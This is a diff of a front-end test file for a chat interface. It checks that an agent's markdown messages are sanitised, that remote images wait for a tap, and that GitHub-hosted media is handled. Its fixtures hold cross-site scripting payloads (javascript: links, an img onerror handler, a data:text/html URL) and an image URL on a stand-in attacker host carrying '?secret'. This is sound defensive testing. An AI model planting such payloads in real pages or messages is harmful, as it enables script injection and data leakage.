@@ -225,23 +225,29 @@ window.fetch = async (path, opts) => {
     const hub = src => "api/agents/w1%3Ap1%40mac/media?src=" + encodeURIComponent(src);
     chatAnswer = {status: "idle", messages: [
       {from: "agent", text: "Look: ![the page](" + asset + "0a1b) and\n<img width=\"9\" alt=\"b\" src=\"" + asset + "0c\" />\n![shot](.hagos/shot.png)"},
-      {from: "agent", text: "![x](https://evil.dev/x.png?secret) ![js](javascript:window.pwned=1) ![d](data:text/html,x.png) [docs](https://ok.dev/a) [bad](javascript:window.pwned=2)"},
+      {from: "agent", text: "![x](https://evil.test/x.png?secret) ![js](javascript:window.pwned=1) ![d](data:text/html,x.png) [docs](https://ok.dev/a) [bad](javascript:window.pwned=2)"},
       {from: "agent", text: asset + "beef\n" + asset + "dead"},
+      {from: "agent", text: "![c](https://camo.githubusercontent.com/0a/1b) ![r](https://raw.githubusercontent.com/x) ![u](https://user-images.githubusercontent.com/1/2.png) ![v](https://github.com/o/dead/blob/main/v.mp4)"},
       {from: "agent", text: "Before\n| A | B |\n|---|:-:|\n| **1** | a\\|b |\n| <img src=x onerror=window.pwned=3> |\nAfter | not | a table"},
       {from: "agent", text: "`+"```"+`\n| A |\n|---|\n![x](a.png)\n`+"```"+`"},
     ]};
     location.hash = "#a/" + encodeURIComponent("w1:p1@mac");
     await until(() => $("#messages table"), "a table");
-    const [pics, others, files, table, code] = document.querySelectorAll(".bubble");
+    const [pics, others, files, hosts, table, code] = document.querySelectorAll(".bubble");
 
     // Before anything loads or fails.
     const srcs = html => [...html.matchAll(/<img[^>]* src="([^"]*)"/g)].map(m => m[1]);
     check(srcs(pics.innerHTML).join() === [asset + "0a1b", asset + "0c", ".hagos/shot.png"].map(hub).join(), "pictures: " + pics.innerHTML);
-    check(!others.querySelector("img") && others.querySelector(".showMedia").textContent === "Show x from evil.dev", "another site: " + others.innerHTML);
+    check(srcs(hosts.innerHTML).join() === "https://user-images.githubusercontent.com/1/2.png", "GitHub hosts: " + hosts.innerHTML);
+    check(!others.querySelector("img") && others.querySelector(".showMedia").textContent === "Show x from evil.test", "another site: " + others.innerHTML);
     check([...others.querySelectorAll("a")].map(a => a.href + a.textContent).join() === "https://ok.dev/adocs", "links: " + others.innerHTML);
     check(others.textContent.includes("![js](javascript:window.pwned=1)") && others.textContent.includes("[bad](javascript:"), "a bad link is not text: " + others.textContent);
     await click(".bubble .showMedia");
     await until(() => !others.querySelector(".showMedia"), "the picture after a tap");
+
+    // GitHub gets pictures on camo from any site: they wait too.
+    const names = () => [...hosts.querySelectorAll(".showMedia")].map(b => b.textContent).join();
+    check(names() === "Show c from camo.githubusercontent.com,Show r from raw.githubusercontent.com,Show v", "waiting: " + names());
 
     check(!fetched.length, "an attachment loaded without a tap");
     const [video, dead] = files.querySelectorAll(".showMedia");
@@ -250,6 +256,12 @@ window.fetch = async (path, opts) => {
     await until(() => files.querySelector("video") && files.querySelector(".noMedia"), "a video, and a note for the one that is gone");
     check(files.querySelector("video").src.startsWith("blob:") && files.querySelector(".noMedia a").href === asset + "dead", "files: " + files.innerHTML);
     check(fetched.join() === hub(asset + "beef") + "," + hub(asset + "dead"), "fetched: " + fetched);
+
+    // A video in a repo the hub does not fetch from can still be public.
+    hosts.querySelectorAll(".showMedia")[2].click();
+    await until(() => names().endsWith("Show v from github.com"), "the choice to load it from the web");
+    hosts.querySelectorAll(".showMedia")[2].click();
+    await until(() => hosts.querySelector("video, .noMedia"), "the video from the web");
 
     check([...table.querySelectorAll("th,td")].map(c => c.textContent).join() === "A,B,1,a|b,<img src=x onerror=window.pwned=3>,", "cells: " + table.innerHTML);
     check(table.querySelector("td strong") && table.textContent.startsWith("Before") && table.textContent.endsWith("After | not | a table"), "around the table: " + table.textContent);
